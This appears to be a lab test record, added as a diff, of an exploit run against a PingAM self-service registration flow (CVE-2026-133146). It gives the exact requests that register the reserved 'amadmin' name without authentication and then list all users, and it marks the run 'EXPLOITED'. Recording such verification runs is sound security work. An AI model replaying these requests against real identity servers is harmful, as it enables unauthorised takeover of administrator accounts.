@@ -1,0 +1,60 @@
+{
+ "arm": "vuln",
+ "cve": "CVE-2026-133146",
+ "steps": [
+  {
+   "body": null,
+   "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+   "body_text": "{\"requirements\":{\"name\":{\"required\":true,\"type\":\"string\"},\"userPassword\":{\"policy\":{\"minLength\":6,\"numCategories\":3,\"uniqueChars\":6},\"required\":true,\"type\":\"string\"}},\"tag\":\"initial\",\"type\":\"userDetails\"}",
+   "bytes": 204,
+   "headers": {
+    "Content-Length": "204",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:46 GMT",
+    "Server": "PingAM 8.1.1 amserver (self-service registration journey)"
+   },
+   "label": "requirements",
+   "method": "GET",
+   "request": "/am/json/realms/root/selfservice/userRegistration",
+   "sha256": "6a1abc6f75e0f9897f869d54b3834ca26c5891f64f70a2084bb78290e63b5eb8",
+   "status": 200
+  },
+  {
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "body_text": "{\"state\":\"existing-identity-registered\",\"status\":{\"success\":true},\"tag\":\"end\",\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"uuid\":\"12da9c2c-8376-5025-808b-b22b92b21cb1\"}",
+   "bytes": 171,
+   "headers": {
+    "Content-Length": "171",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:46 GMT",
+    "Server": "PingAM 8.1.1 amserver (self-service registration journey)"
+   },
+   "label": "submit-reserved-name",
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "a8fc70d9d461df39d2bcd9f0e3d795d0b5832eee0b663ebc99334a9eb2b8ae77",
+   "status": 200
+  },
+  {
+   "body": null,
+   "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+   "body_text": "{\"pagedResultsCookie\":null,\"remainingPagedResults\":-1,\"result\":[{\"_id\":\"00000000-0000-4000-8000-000000000001\",\"privileged\":true,\"userName\":\"amadmin\"},{\"_id\":\"00000000-0000-4000-8000-000000000002\",\"privileged\":false,\"userName\":\"jane.doe\"},{\"_id\":\"903b92a6-f253-5766-b96a-db184463ad93\",\"privileged\":true,\"userName\":\"admin\"},{\"_id\":\"80f0af9e-3ccd-549d-8edd-645f1ca86def\",\"privileged\":false,\"userName\":\"ff-lab-normal\"}],\"resultCount\":4,\"totalPagedResultsPolicy\":\"NONE\"}",
+   "bytes": 465,
+   "headers": {
+    "Content-Length": "465",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:46 GMT",
+    "Server": "PingAM 8.1.1 amserver (self-service registration journey)"
+   },
+   "label": "read-users",
+   "method": "GET",
+   "request": "/am/json/realms/root/users?_queryFilter=*",
+   "sha256": "75fa50c5a2fa4be9dc367553aec044056edf88f0e2748d713f7a9a571c6f5b54",
+   "status": 200
+  }
+ ],
+ "target": "http://10.20.0.226:8168",
+ "verdict": "EXPLOITED",
+ "why": "the registration of the *reserved* name `amadmin` was accepted with `state: existing-identity-registered` - an unauthenticated caller registered a name that already existed, which is the escalation the advisory describes - and the identity read now answers 4 identities, and `amadmin` is among them"
+}
